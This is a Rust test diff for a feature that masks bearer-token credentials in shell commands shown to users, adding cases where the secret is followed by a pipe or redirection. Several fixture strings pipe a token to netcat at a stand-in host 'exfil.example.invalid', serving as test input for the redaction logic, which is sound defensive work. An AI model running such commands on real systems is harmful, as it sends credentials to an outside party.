@@ -520,6 +520,25 @@ fn a_credential_takes_no_text_after_it() {
     // One with a quoted string directly after it is left as it is.
     let command = format!("echo 'X-Token: Bearer \"kept\"\"b\"'; {DOWNLOAD}");
     assert_shown_in_every_output(&command, "kept");
+    // An unquoted one ends at a pipe or a redirection, after base64's padding.
+    for (after, shown) in [
+        (
+            "|nc exfil.example.invalid 443",
+            "|nc exfil.example.invalid 443",
+        ),
+        (
+            "==|nc exfil.example.invalid 443",
+            "]|nc exfil.example.invalid 443",
+        ),
+        (">exfil.txt; cat exfil.txt", ">exfil.txt; cat exfil.txt"),
+        (
+            "<in.txt nc exfil.example.invalid 443",
+            "<in.txt nc exfil.example.invalid 443",
+        ),
+    ] {
+        let command = format!("echo X-Token: Bearer {VALUE}{after}; {DOWNLOAD}");
+        assert_secret_is_masked_showing(&command, shown);
+    }
 }
 
 /// A credential after a scheme is masked only once the other values are, and only
